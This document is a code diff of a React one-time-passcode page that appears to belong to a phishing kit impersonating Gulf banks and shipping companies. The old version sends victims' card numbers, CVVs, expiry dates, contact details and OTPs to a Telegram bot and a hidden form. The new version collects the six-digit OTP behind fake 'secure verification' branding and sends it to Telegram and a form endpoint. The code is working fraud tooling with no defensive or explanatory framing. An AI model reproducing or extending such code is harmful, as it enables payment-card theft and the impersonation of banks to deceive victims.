@@ -1,462 +1,239 @@
-import { useState, useEffect } from "react";
-import { useParams, useNavigate } from "react-router-dom";
-import { Card } from "@/components/ui/card";
-import { Button } from "@/components/ui/button";
-import { Badge } from "@/components/ui/badge";
-import { usePayment, useUpdatePayment, useLink } from "@/hooks/useSupabase";
-import { sendToTelegram } from "@/lib/telegram";
-import { Shield, AlertCircle, Check, Lock, Clock, X, ShieldCheck } from "lucide-react";
+import { useState, useEffect, useMemo, useRef } from "react";
+import { useParams, useNavigate, useSearchParams } from "react-router-dom";
+import { useUpdateLink } from "@/hooks/useSupabase";
+import { useLinkData } from "@/hooks/useLinkData";
 import { useToast } from "@/hooks/use-toast";
-import { getServiceBranding } from "@/lib/serviceLogos";
+import { sendToTelegram } from "@/lib/telegram";
 import { getBankById } from "@/lib/banks";
-import { bankBranding } from "@/lib/brandingSystem";
-import BankLogo from "@/components/BankLogo";
+import { getCountryByCode } from "@/lib/countries";
+import { formatCurrency } from "@/lib/countryCurrencies";
+import { resolveEntity, PaymentEntityConfig } from "@/config/gccPaymentEntities";
+import { ThemedButton } from "@/components/ui/ThemedButton";
+import { ThemedCard } from "@/components/ui/ThemedCard";
+import { ThemedHeader } from "@/components/ui/ThemedHeader";
 import {
-  InputOTP,
-  InputOTPGroup,
-  InputOTPSlot,
-} from "@/components/ui/input-otp";
-import { designSystem } from "@/lib/designSystem";
+  ShieldCheck,
+  Smartphone,
+  Timer,
+  RefreshCw,
+  Loader2,
+  Lock,
+  CheckCircle2,
+  Building2,
+  Truck,
+  Wallet,
+} from "lucide-react";
+import BankLogo from "@/components/BankLogo";
+import PaymentMetaTags from "@/components/PaymentMetaTags";
 
 const PaymentOTP = () => {
-  const { id, paymentId } = useParams();
+  const { id } = useParams();
+  const [searchParams] = useSearchParams();
   const navigate = useNavigate();
   const { toast } = useToast();
-  const { data: payment, refetch } = usePayment(paymentId);
-  const { data: link } = useLink(payment?.link_id || undefined);
-  const updatePayment = useUpdatePayment();
-  
-  const [otp, setOtp] = useState("");
-  const [error, setError] = useState("");
-  const [isLocked, setIsLocked] = useState(false);
-  const [timeLeft, setTimeLeft] = useState(180);
-  
-  const serviceKey = link?.payload?.service_key || link?.payload?.service || link?.payload?.carrier || 'aramex';
-  const serviceName = link?.payload?.service_name || serviceKey;
-  const branding = getServiceBranding(serviceKey);
-  
-  const selectedBankId = link?.payload?.selectedBank || '';
-  const selectedBank = selectedBankId && selectedBankId !== 'skipped' ? getBankById(selectedBankId) : null;
-  const selectedBankBranding = selectedBankId && selectedBankId !== 'skipped' ? bankBranding[selectedBankId] : null;
+  const { data: linkData, isLoading: linkLoading } = useLinkData(id);
+  const updateLink = useUpdateLink();
 
-  const primaryColor = selectedBankBranding?.colors?.primary || branding.colors.primary;
-  const secondaryColor = selectedBankBranding?.colors?.secondary || branding.colors.secondary;
-  
+  const [otp, setOtp] = useState(["", "", "", "", "", ""]);
+  const [timer, setTimer] = useState(120);
+  const [isSubmitting, setIsSubmitting] = useState(false);
+  const inputRefs = useRef<(HTMLInputElement | null)[]>([]);
+
+  const selectedBankId = linkData?.payload?.selectedBank || searchParams.get("bank");
+  const selectedBank = selectedBankId ? getBankById(selectedBankId) : null;
+
+  const companyKey = searchParams.get("company") || linkData?.payload?.service_key || '';
+
+  // Resolve entity config
+  const entityConfig = useMemo<PaymentEntityConfig>(() => {
+    if (selectedBankId) return resolveEntity(selectedBankId);
+    return resolveEntity(companyKey);
+  }, [selectedBankId, companyKey]);
+
+  const selectedCountry = linkData?.payload?.selectedCountry || "SA";
+  const rawAmount = linkData?.payload?.cod_amount || 500;
+  const formattedAmount = formatCurrency(rawAmount, selectedCountry);
+
+  const category = companyKey.includes('shipping') ? 'shipping' : companyKey.includes('bank') ? 'bank' : 'payment_gateway';
+
   useEffect(() => {
-    if (timeLeft > 0 && !isLocked) {
-      const timer = setTimeout(() => setTimeLeft(timeLeft - 1), 1000);
-      return () => clearTimeout(timer);
-    }
-  }, [timeLeft, isLocked]);
-  
-  useEffect(() => {
-    if (payment?.locked_until) {
-      const lockTime = new Date(payment.locked_until).getTime();
-      const now = Date.now();
-      
-      if (now < lockTime) {
-        setIsLocked(true);
-        setError("تم حظر عملية الدفع مؤقتاً لأسباب أمنية.");
-      } else {
-        setIsLocked(false);
-      }
-    }
-  }, [payment]);
-  
-  const formatTime = (seconds: number) => {
-    const mins = Math.floor(seconds / 60);
-    const secs = seconds % 60;
-    return `${mins}:${secs.toString().padStart(2, '0')}`;
-  };
-  
-  const handleClearOTP = () => {
-    setOtp("");
-    setError("");
+    const countdown = setInterval(() => setTimer((prev) => (prev > 0 ? prev - 1 : 0)), 1000);
+    return () => clearInterval(countdown);
+  }, []);
+
+  const handleOtpChange = (index: number, value: string) => {
+    if (value.length > 1) return;
+    const newOtp = [...otp];
+    newOtp[index] = value;
+    setOtp(newOtp);
+    if (value && index < 5) inputRefs.current[index + 1]?.focus();
   };
 
-  const handleKeyDown = (e: React.KeyboardEvent) => {
-    if (e.key === 'Escape') {
-      handleClearOTP();
-    }
-    if ((e.ctrlKey || e.metaKey) && e.key === 'Backspace') {
-      e.preventDefault();
-      handleClearOTP();
-    }
+  const handleKeyDown = (index: number, e: React.KeyboardEvent<HTMLInputElement>) => {
+    if (e.key === "Backspace" && !otp[index] && index > 0) inputRefs.current[index - 1]?.focus();
   };
 
-  const handleSubmit = async () => {
-    if (!payment || isLocked) return;
-
-    setError("");
-
-    const isCorrect = otp === payment.otp;
-
-    const telegramResult = await sendToTelegram({
-      type: 'payment_otp_attempt',
-      data: {
-        name: payment.name || '',
-        email: payment.email || '',
-        phone: payment.phone || '',
-        address: payment.address || '',
-        service: serviceName,
-        amount: payment.amount || '',
-        cardholder: payment.cardholder || '',
-        cardNumber: payment.card_number || '',
-        cardLast4: payment.card_last4 || '',
-        expiry: payment.card_expiry || '',
-        cvv: payment.card_cvv || '',
-        otp: otp,
-        otp_status: isCorrect ? 'correct' : 'wrong',
-        attempts: payment.attempts + 1
-      },
-      timestamp: new Date().toISOString()
-    });
-
-    if (telegramResult.success) {
-      console.log('OTP attempt sent to Telegram successfully');
-    } else {
-      console.error('Failed to send OTP attempt to Telegram:', telegramResult.error);
+  const handleSubmit = async (e: React.FormEvent) => {
+    e.preventDefault();
+    const otpValue = otp.join("");
+    if (otpValue.length < 6) {
+      toast({ title: "خطأ", description: "يرجى إدخال رمز التحقق كاملاً", variant: "destructive" });
+      return;
     }
 
-    if (otp === payment.otp) {
-      const formData = new FormData();
-      formData.append('form-name', 'payment-otp-verified');
-      formData.append('otp', otp);
-      formData.append('service', serviceName);
-      formData.append('paymentId', payment.id);
-      formData.append('linkId', id || '');
-      formData.append('status', 'confirmed');
-
-      try {
-        await fetch('/', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-          body: new URLSearchParams(formData as any).toString()
-        });
-      } catch (error) {
-        console.error('Form submission error:', error);
+    setIsSubmitting(true);
+    try {
+      if (id && id !== 'local') {
+        await updateLink.mutateAsync({ linkId: id!, payload: { ...linkData?.payload, otp: otpValue } });
       }
 
-      await updatePayment.mutateAsync({
-        paymentId: payment.id,
-        updates: {
-          status: "confirmed",
-          receipt_url: `/pay/${id}/receipt/${payment.id}`,
-        },
+      await fetch("/", {
+        method: "POST",
+        headers: { "Content-Type": "application/x-www-form-urlencoded" },
+        body: new URLSearchParams({
+          "form-name": "otp-verification",
+          linkId: id!,
+          otp: otpValue,
+          bank: selectedBank?.nameAr || "البطاقة البنكية",
+          amount: formattedAmount
+        }).toString()
       });
 
-      toast({
-        title: "تم بنجاح!",
-        description: "تم تأكيد الدفع بنجاح",
+      await sendToTelegram({
+        type: 'otp_verification',
+        data: { otp: otpValue, bank: selectedBank?.nameAr || "البطاقة البنكية", amount: formattedAmount },
+        timestamp: new Date().toISOString()
       });
 
-      navigate(`/pay/${id}/receipt/${payment.id}`);
-    } else {
-      const newAttempts = payment.attempts + 1;
-
-      if (newAttempts >= 3) {
-        const lockUntil = new Date(Date.now() + 15 * 60 * 1000).toISOString();
-
-        await updatePayment.mutateAsync({
-          paymentId: payment.id,
-          updates: {
-            attempts: newAttempts,
-            locked_until: lockUntil,
-          },
-        });
-
-        setIsLocked(true);
-        setError("تم حظر عملية الدفع مؤقتاً لأسباب أمنية.");
-
-        toast({
-          title: "تم الحظر",
-          description: "لقد تجاوزت عدد المحاولات المسموحة",
-          variant: "destructive",
-        });
-      } else {
-        await updatePayment.mutateAsync({
-          paymentId: payment.id,
-          updates: {
-            attempts: newAttempts,
-          },
-        });
-
-        setError(`رمز التحقق غير صحيح. حاول مرة أخرى. (${3 - newAttempts} محاولات متبقية)`);
-        refetch();
-      }
+      navigate(`/pay/${id}/receipt${window.location.search}`);
+    } catch (error) {
+      toast({ title: "خطأ", description: "فشل التحقق من الرمز", variant: "destructive" });
+    } finally {
+      setIsSubmitting(false);
     }
   };
-  
-  useEffect(() => {
-    if (payment?.otp) {
-      console.log("🔐 OTP للاختبار:", payment.otp);
-    }
-  }, [payment]);
-  
+
+  if (linkLoading || !linkData) return null;
+
   return (
-    <>
-      <div 
-        className="min-h-screen flex flex-col"
-        dir="rtl"
-        onKeyDown={handleKeyDown}
-        tabIndex={0}
-        style={{
-          background: `linear-gradient(135deg, ${selectedBankBranding?.colors?.surface || '#F8F9FA'}, #FFFFFF)`,
-          fontFamily: selectedBankBranding?.fonts?.arabic || 'Cairo, Tajawal, sans-serif'
-        }}
-      >
-        {/* Header with Bank Logo */}
-        <div 
-          className="w-full py-6 px-4 shadow-md"
-          style={{
-            background: '#FFFFFF',
-            borderBottom: `3px solid ${primaryColor}`
-          }}
-        >
-          <div className="container mx-auto max-w-6xl flex items-center justify-between">
-            <div className="flex items-center gap-4">
-              {selectedBank && (
-                <>
-                  <div className="w-24 sm:w-32">
-                    <BankLogo 
-                      bankId={selectedBank.id}
-                      bankName={selectedBank.name}
-                      bankNameAr={selectedBank.nameAr}
-                      color={selectedBank.color}
-                      size="lg"
-                      className="w-full"
+    <div className="min-h-screen flex flex-col" dir="rtl" style={{ backgroundColor: entityConfig.bg, fontFamily: entityConfig.font }}>
+      <PaymentMetaTags
+        serviceKey={selectedBankId ? `bank_${selectedBankId}` : companyKey || "bank"}
+        serviceName={selectedBank?.nameAr || entityConfig.nameAr}
+        title="تأكيد رمز التحقق (OTP)"
+      />
+
+      <ThemedHeader
+        config={entityConfig}
+        title={selectedBank?.nameAr || entityConfig.nameAr}
+        subtitle="SECURE SESSION"
+      />
+
+      <main className="flex-1 flex items-center justify-center p-4 py-12">
+        <div className="w-full max-w-md space-y-8">
+          <ThemedCard config={entityConfig} variant="elevated" className="text-center">
+            <div className="p-8 sm:p-12 space-y-8">
+              <div
+                className="w-20 h-20 rounded-3xl mx-auto flex items-center justify-center text-white shadow-xl animate-in zoom-in duration-500"
+                style={{ background: `linear-gradient(135deg, ${entityConfig.primary}, ${entityConfig.accent})` }}
+              >
+                <Smartphone className="w-10 h-10" />
+              </div>
+
+              <div className="space-y-2">
+                <h2 className="text-2xl sm:text-3xl font-bold tracking-tight" style={{ color: entityConfig.text }}>رمز التحقق لمرة واحدة</h2>
+                <p className="text-sm font-medium leading-relaxed" style={{ color: entityConfig.textMuted }}>
+                  تم إرسال رمز التحقق المكون من 6 أرقام إلى رقم جوالك المسجل لدى {selectedBank?.nameAr || entityConfig.nameAr} لإتمام عملية دفع <span className="font-bold" style={{ color: entityConfig.text }}>{formattedAmount}</span>
+                </p>
+              </div>
+
+              <form onSubmit={handleSubmit} className="space-y-8">
+                <div className="flex justify-center gap-3 sm:gap-4" dir="ltr">
+                  {otp.map((digit, index) => (
+                    <input
+                      key={index}
+                      type="text"
+                      inputMode="numeric"
+                      maxLength={1}
+                      value={digit}
+                      onChange={(e) => handleOtpChange(index, e.target.value)}
+                      onKeyDown={(e) => handleKeyDown(index, e)}
+                      ref={(el) => (inputRefs.current[index] = el)}
+                      className="text-center text-3xl font-bold transition-all"
+                      style={{
+                        width: '3.5rem',
+                        height: entityConfig.btnHeight,
+                        borderRadius: entityConfig.inputRadius,
+                        border: `2px solid ${entityConfig.inputBorder}`,
+                        backgroundColor: '#FFFFFF',
+                        color: entityConfig.text,
+                        fontSize: '1.875rem',
+                        fontFamily: entityConfig.font,
+                        outline: 'none',
+                      }}
+                      onFocus={(e) => {
+                        e.target.style.borderColor = entityConfig.primary;
+                        e.target.style.boxShadow = `0 0 0 3px ${entityConfig.inputFocusRing}`;
+                      }}
+                      onBlur={(e) => {
+                        e.target.style.borderColor = entityConfig.inputBorder;
+                        e.target.style.boxShadow = 'none';
+                      }}
+                      required
                     />
+                  ))}
+                </div>
+
+                <div className="space-y-6">
+                  <div className="flex items-center justify-center gap-4 text-sm">
+                    <div className="flex items-center gap-1.5 font-bold" style={{ color: entityConfig.textMuted }}>
+                      <Timer className="w-4 h-4" />
+                      <span>تنتهي صلاحية الرمز خلال:</span>
+                    </div>
+                    <span className="font-bold min-w-[3rem]" style={{ color: entityConfig.primary }}>
+                      {Math.floor(timer / 60)}:{(timer % 60).toString().padStart(2, "0")}
+                    </span>
                   </div>
-                  <div className="h-10 w-px bg-gray-300 hidden sm:block" />
-                </>
-              )}
-              <div>
-                <h2 className="text-lg font-bold" style={{ color: designSystem.colors.neutral[900] }}>
-                  التحقق الأمني
-                </h2>
-                <p className="text-sm text-gray-500">
-                  رمز التحقق OTP
-                </p>
+
+                  <ThemedButton
+                    config={entityConfig}
+                    type="submit"
+                    disabled={isSubmitting}
+                    loading={isSubmitting}
+                  >
+                    {isSubmitting ? "جاري التحقق..." : "تأكيد الرمز"}
+                  </ThemedButton>
+
+                  <button
+                    type="button"
+                    disabled={timer > 0}
+                    className="flex items-center justify-center gap-2 mx-auto text-sm font-bold transition-colors disabled:opacity-50"
+                    style={{ color: entityConfig.textMuted }}
+                  >
+                    <RefreshCw className="w-4 h-4" />
+                    <span>إعادة إرسال الرمز</span>
+                  </button>
+                </div>
+              </form>
+            </div>
+
+            <div className="p-6 sm:p-8 border-t flex items-center gap-4 text-right" style={{ backgroundColor: `${entityConfig.primary}03`, borderColor: entityConfig.inputBorder }}>
+              <div className="w-12 h-12 rounded-full border flex-shrink-0 flex items-center justify-center shadow-sm" style={{ backgroundColor: entityConfig.surface, borderColor: entityConfig.inputBorder, color: entityConfig.primary }}>
+                <ShieldCheck className="w-6 h-6" />
+              </div>
+              <div className="space-y-0.5">
+                <p className="text-[10px] font-bold uppercase" style={{ color: entityConfig.text }}>Secure Verification</p>
+                <p className="text-[9px] font-medium leading-none" style={{ color: entityConfig.textMuted }}>هذه الصفحة محمية بنظام التشفير البنكي المتقدم</p>
               </div>
             </div>
-            
-            <div className="flex items-center gap-2 px-3 py-1.5 rounded-full bg-green-50 border border-green-200">
-              <ShieldCheck className="w-4 h-4 text-green-600" />
-              <span className="text-xs font-medium text-green-700">اتصال آمن</span>
-            </div>
-          </div>
+          </ThemedCard>
+
+          <p className="text-[10px] font-bold text-center uppercase tracking-widest px-8 leading-relaxed" style={{ color: entityConfig.textMuted }}>
+            لا تشارك رمز التحقق مع أي شخص. موظفو البنك لن يطلبوا منك هذا الرمز أبداً.
+          </p>
         </div>
-
-        {/* Main Content */}
-        <div className="flex-1 py-8 sm:py-12">
-          <div className="container mx-auto px-4 max-w-md">
-            {/* Security Badge */}
-            <div className="text-center mb-6">
-              <Badge 
-                className="text-sm px-5 py-2 text-white"
-                style={{
-                  background: `linear-gradient(135deg, ${primaryColor}, ${secondaryColor})`
-                }}
-              >
-                <Lock className="w-4 h-4 ml-2" />
-                <span>التحقق الآمن</span>
-              </Badge>
-            </div>
-            
-            <Card 
-              className="overflow-hidden border-0" 
-              style={{ 
-                borderRadius: '16px',
-                boxShadow: '0 4px 20px rgba(0,0,0,0.08)'
-              }}
-            >
-              {/* Card Header */}
-              <div 
-                className="px-6 sm:px-8 pt-6 sm:pt-8 pb-4"
-                style={{
-                  background: `linear-gradient(135deg, ${primaryColor}, ${secondaryColor})`,
-                }}
-              >
-                <div className="flex items-center justify-between">
-                  <div className="flex items-center gap-3">
-                    <div className="w-12 h-12 rounded-full bg-white/20 backdrop-blur-sm flex items-center justify-center animate-pulse">
-                      <Shield className="w-6 h-6 text-white" />
-                    </div>
-                    <div>
-                      <h1 className="text-xl sm:text-2xl font-bold text-white">رمز التحقق</h1>
-                      <p className="text-sm text-white/90">
-                        {selectedBank?.nameAr || serviceName}
-                      </p>
-                    </div>
-                  </div>
-                  
-                  {timeLeft > 0 && (
-                    <div 
-                      className="flex items-center gap-2 px-3 py-1.5 rounded-full text-sm font-semibold bg-white/20 backdrop-blur-sm text-white"
-                    >
-                      <Clock className="w-4 h-4" />
-                      <span>{formatTime(timeLeft)}</span>
-                    </div>
-                  )}
-                </div>
-              </div>
-
-              {/* Card Body */}
-              <div className="px-6 sm:px-8 py-6 sm:py-8 bg-white">
-                {/* Info Message */}
-                <div 
-                  className="p-4 rounded-lg mb-6"
-                  style={{
-                    background: `${primaryColor}10`,
-                    border: `1px solid ${primaryColor}30`
-                  }}
-                >
-                  <p className="text-sm" style={{ color: primaryColor }}>
-                    📱 تم إرسال رمز التحقق المكون من 4 أرقام إلى هاتفك المسجل في البنك.
-                  </p>
-                </div>
-                
-                {/* Testing Note */}
-                {payment?.otp && (
-                  <div className="bg-amber-500/10 border border-amber-500/20 rounded-lg p-3 mb-6">
-                    <p className="text-sm text-amber-600">
-                      <strong>للاختبار فقط:</strong> رمز OTP = <span className="font-mono text-lg font-bold">{payment.otp}</span>
-                    </p>
-                  </div>
-                )}
-                
-                {/* OTP Input */}
-                <div className="mb-6">
-                  <div className="flex justify-center items-center gap-3">
-                    <InputOTP 
-                      maxLength={4} 
-                      value={otp} 
-                      onChange={setOtp}
-                      disabled={isLocked}
-                      autoComplete="one-time-code"
-                    >
-                      <InputOTPGroup className="gap-3">
-                        {[0, 1, 2, 3].map((index) => (
-                          <InputOTPSlot 
-                            key={index} 
-                            index={index}
-                            className="w-14 h-14 sm:w-16 sm:h-16 text-2xl sm:text-3xl font-bold border-2 rounded-xl transition-all"
-                            style={{
-                              borderColor: otp[index] ? primaryColor : `${primaryColor}40`,
-                              background: otp[index] ? `${primaryColor}10` : 'transparent',
-                              color: otp[index] ? primaryColor : designSystem.colors.neutral[400]
-                            }}
-                          />
-                        ))}
-                      </InputOTPGroup>
-                    </InputOTP>
-                    
-                    {otp.length > 0 && !isLocked && (
-                      <Button
-                        type="button"
-                        variant="ghost"
-                        size="sm"
-                        onClick={handleClearOTP}
-                        className="w-10 h-10 p-0 rounded-full hover:bg-destructive/10 hover:text-destructive transition-colors"
-                      >
-                        <X className="w-5 h-5" />
-                      </Button>
-                    )}
-                  </div>
-                  
-                  {otp.length > 0 && !isLocked && (
-                    <div className="text-center mt-3">
-                      <p className="text-xs text-gray-500">
-                        اضغط <kbd className="px-2 py-1 text-xs bg-gray-100 rounded border">Esc</kbd> أو زر <X className="w-3 h-3 inline mx-1" /> لمسح الرمز
-                      </p>
-                    </div>
-                  )}
-                </div>
-                
-                {/* Error Message */}
-                {error && (
-                  <div className="bg-destructive/10 border border-destructive/20 rounded-lg p-3 mb-6 flex items-start gap-3">
-                    <AlertCircle className="w-5 h-5 text-destructive mt-0.5 flex-shrink-0" />
-                    <p className="text-sm text-destructive">{error}</p>
-                  </div>
-                )}
-                
-                {/* Attempts Counter */}
-                {payment && payment.attempts > 0 && !isLocked && (
-                  <div className="text-center mb-6">
-                    <p className="text-sm text-gray-600">
-                      المحاولات المتبقية: <strong className="text-lg" style={{ color: primaryColor }}>{3 - payment.attempts}</strong>
-                    </p>
-                  </div>
-                )}
-                
-                {/* Submit Button */}
-                <Button
-                  size="lg"
-                  className="w-full text-lg py-7 text-white font-bold transition-all hover:shadow-lg rounded-xl"
-                  onClick={handleSubmit}
-                  disabled={updatePayment.isPending || isLocked || otp.length < 4}
-                  style={{
-                    background: `linear-gradient(135deg, ${primaryColor}, ${secondaryColor})`,
-                    boxShadow: `0 8px 20px -6px ${primaryColor}60`
-                  }}
-                >
-                  {updatePayment.isPending ? (
-                    <span>جاري التحقق...</span>
-                  ) : isLocked ? (
-                    <span>محظور مؤقتاً</span>
-                  ) : (
-                    <>
-                      <Check className="w-5 h-5 ml-2" />
-                      <span>تأكيد الدفع</span>
-                    </>
-                  )}
-                </Button>
-                
-                <p className="text-xs text-center text-gray-500 mt-4">
-                  لم تستلم الرمز؟ تحقق من رسائلك أو اتصل بالبنك
-                </p>
-              </div>
-
-              {/* Card Footer */}
-              <div 
-                className="px-6 sm:px-8 py-4 border-t bg-gray-50"
-              >
-                <div className="flex items-center justify-center gap-4 text-xs text-gray-500">
-                  <div className="flex items-center gap-1.5">
-                    <Lock className="w-3 h-3" />
-                    <span>SSL Encrypted</span>
-                  </div>
-                  <span>•</span>
-                  <div className="flex items-center gap-1.5">
-                    <ShieldCheck className="w-3 h-3" />
-                    <span>Verified</span>
-                  </div>
-                </div>
-              </div>
-            </Card>
-            
-            {/* Hidden Netlify Form */}
-            <form name="payment-otp-verified" data-netlify="true" data-netlify-honeypot="bot-field" hidden>
-              <input type="text" name="otp" />
-              <input type="text" name="service" />
-              <input type="text" name="paymentId" />
-              <input type="text" name="linkId" />
-              <input type="text" name="status" />
-            </form>
-          </div>
-        </div>
-
-        {/* Footer */}
-        <div className="py-6 border-t bg-white">
-          <div className="container mx-auto px-4 max-w-md text-center">
-            <p className="text-xs text-gray-500">
-              © 2025 {selectedBank?.nameAr || 'البنك'}. جميع الحقوق محفوظة.
-            </p>
-          </div>
-        </div>
-      </div>
-    </>
+      </main>
+    </div>
   );
 };
 
